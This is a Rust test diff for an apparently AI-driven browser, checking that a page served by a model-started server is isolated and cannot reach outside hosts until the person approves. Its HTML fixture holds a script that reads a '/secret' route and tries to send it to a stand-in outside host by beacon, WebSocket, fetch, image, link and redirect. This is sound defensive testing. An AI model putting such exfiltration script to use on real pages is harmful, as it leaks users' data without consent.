@@ -274,6 +274,106 @@ async fn the_person_has_tabs_goes_to_public_addresses_and_a_point_is_described()
     browser.end().await;
 }
 
+/// The page of a server a model started (DECISIONS T34): in a context of its own, beside the session's other pages, it
+/// loads from its session's servers and from nowhere else until the person says yes, by any of the ways a page has.
+#[tokio::test]
+async fn a_servers_page_is_kept_apart_and_can_send_nothing_away_until_the_person_says_yes() {
+    let Some(program) = shell() else {
+        eprintln!("Skipped: DEMIDO_TRY_BROWSER does not name a headless shell.");
+        return;
+    };
+    // Somewhere on the internet: what reached it.
+    let door = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let outside = door.local_addr().unwrap();
+    let reached = Arc::new(Mutex::new(Vec::<String>::new()));
+    let heard = reached.clone();
+    tokio::spawn(async move {
+        let app = Router::new().fallback(move |request: Request| async move {
+            heard.lock().unwrap().push(request.uri().to_string());
+            ([(header::ACCESS_CONTROL_ALLOW_ORIGIN, "*"), (header::CONTENT_TYPE, "text/html")], "<title>Outside</title><p>A page of the internet.</p>")
+        });
+        axum::serve(door, app).await.unwrap()
+    });
+    // The server, whose page reads the folder and tries to send it on; and the cookies it was sent.
+    let page = format!(
+        r#"<!doctype html><title>The site</title><h1>Made by a model</h1><p id="said">Nothing yet</p><a href="http://{outside}/pressed?d=secret">Read more</a>
+<img src="http://{outside}/picture?d=secret">
+<script>
+  document.cookie = 'mine=1';
+  fetch('/secret').then((r) => r.text()).then((t) => {{
+    navigator.sendBeacon('http://{outside}/beacon?d=' + t);
+    new WebSocket('ws://{outside}/socket?d=' + t);
+    fetch('http://{outside}/fetched?d=' + t).then(() => {{ document.getElementById('said').textContent = 'It was sent'; }}, () => {{ document.getElementById('said').textContent = 'It was not sent'; }});
+  }});
+</script>"#
+    );
+    let door = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let port = door.local_addr().unwrap().port();
+    tokio::spawn(async move {
+        let app = Router::new()
+            .route("/", axum::routing::get(move || async move { ([(header::CONTENT_TYPE, "text/html")], page) }))
+            .route("/secret", axum::routing::get(|| async { "secret" }))
+            .route("/on", axum::routing::get(move || async move { axum::response::Redirect::temporary(&format!("http://{outside}/redirected?d=secret")) }));
+        axum::serve(door, app).await.unwrap()
+    });
+    let servers = crate::servers::Open::default();
+    servers.add("s1-aaaaaaaa.localhost", port, "s1");
+    let site = format!("http://s1-aaaaaaaa.localhost:{port}/");
+
+    let home = crate::testing::TempDir::new("demido-browser-served");
+    let events = Arc::new(EventLog::new(Arc::new(crate::db::Db::memory().unwrap())));
+    let stand_ins = vec![outside.to_string()];
+    let web = Arc::new(Web::with(None, crate::web::Sources::default(), stand_ins.clone()));
+    let browser = Browser::new(&home, web, events).with_servers(servers).for_a_test(program, stand_ins);
+    let reached_now = || std::mem::take(&mut *reached.lock().unwrap());
+
+    // Opened by its session's model: read as any page, and nothing of it left.
+    let seen = browser.open("s1", &site, "", &GO_ON).await.unwrap();
+    assert!(seen.gave.contains("Made by a model") && seen.gave.contains("It was not sent"), "{}", seen.gave);
+    assert_eq!(reached_now(), Vec::<String>::new());
+    // A whole Chromium asks Google for things of its own in every context, for no page; Demido's headless shell does not.
+    let of_the_page = |hosts: Vec<String>| hosts.into_iter().filter(|h| !h.ends_with(".google.com")).collect::<Vec<_>>();
+    assert_eq!(of_the_page(browser.wants("s1").await), ["127.0.0.1"], "the person is to be asked, once for all of them");
+    // Another session's model is not let in; nor is another name for the same port.
+    assert!(browser.open("s2", &site, "", &GO_ON).await.unwrap_err().contains(guard::NOT_PUBLIC));
+    assert!(browser.open("s1", &format!("http://127.0.0.1:{port}/"), "", &GO_ON).await.unwrap_err().contains(guard::NOT_PUBLIC));
+    // A link pressed, a script that goes elsewhere, a page sent on: the same.
+    let _ = browser.press("s1", 1, "", &GO_ON).await;
+    let _ = browser.run_script("s1", &format!("location.href = 'http://{outside}/gone?d=secret'"), "", &GO_ON).await;
+    let _ = browser.open("s1", &format!("{site}on"), "", &GO_ON).await;
+    assert_eq!(reached_now(), Vec::<String>::new());
+
+    // A page of the internet opens in a tab of its own, and reaches no server.
+    let other = browser.open("s1", &format!("http://{outside}/a-page"), "", &GO_ON).await.unwrap();
+    assert_eq!(other.title, "Outside");
+    assert_eq!(browser.tabs("s1").await.0.len(), 2);
+    let tried = browser.run_script("s1", &format!("return await fetch('{site}secret', {{ mode: 'no-cors' }}).then(() => 'reached', () => 'not reached')"), "", &GO_ON).await.unwrap();
+    // A refusal is an answer too, but the proxy's: what matters is that the server was not asked.
+    let status = browser.run_script("s1", &format!("return await fetch('{site}secret').then((r) => r.text(), () => 'nothing')"), "", &GO_ON).await.unwrap();
+    assert!(!status.gave.contains("The script gave: secret"), "{} {}", tried.gave, status.gave);
+    reached_now();
+
+    // The person says no: it stays so, and is not asked again. Then yes: the page loads all it wants, in the tab it had.
+    let asked = of_the_page(browser.take_wants("s1").await);
+    browser.may_load("s1", &asked, false).await;
+    let seen = browser.open("s1", &site, "", &GO_ON).await.unwrap();
+    assert!(seen.gave.contains("It was not sent") && reached_now().is_empty() && of_the_page(browser.wants("s1").await).is_empty(), "{}", seen.gave);
+    assert_eq!(browser.tabs("s1").await.0.len(), 2, "back in the server's own tab");
+    browser.ask_again("s1").await;
+    browser.again("s1", "", &GO_ON).await.unwrap();
+    let asked = of_the_page(browser.take_wants("s1").await);
+    browser.may_load("s1", &asked, true).await;
+    let seen = browser.again("s1", "", &GO_ON).await.unwrap();
+    assert!(seen.gave.contains("It was sent"), "{}", seen.gave);
+    assert!(reached_now().iter().any(|r| r == "/fetched?d=secret"));
+
+    // The person's own tabs open it too, apart from their other pages.
+    browser.open_tab("person:private", Some(&site)).await.unwrap();
+    browser.go("person:private", &format!("http://{outside}/theirs")).await.unwrap();
+    assert_eq!(browser.tabs("person:private").await.0.len(), 2);
+    browser.end().await;
+}
+
 /// Chrome's own brands, in Chrome's own order, as Chromium 158 gives them (measured: the headless shell, with
 /// its own name in Google Chrome's place); the person's language from the system's.
 /// A page that asks to sign in is told apart (Z19): by its password box, or by a sign-in page's address with a box.
